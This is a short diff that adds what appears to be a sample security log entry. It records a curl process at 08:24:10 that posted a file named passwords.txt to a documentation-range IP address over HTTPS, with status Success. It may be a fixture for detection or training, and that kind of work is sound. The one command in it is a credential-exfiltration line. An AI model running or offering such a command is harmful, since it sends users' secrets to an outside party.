@@ -1,0 +1,16 @@
+08:24:10
+
+Destination IP:
+198.51.100.25
+
+Protocol:
+HTTPS (443)
+
+Process:
+curl
+
+Command:
+curl -X POST https://198.51.100.25/upload --data-binary @passwords.txt
+
+Status:
+Success
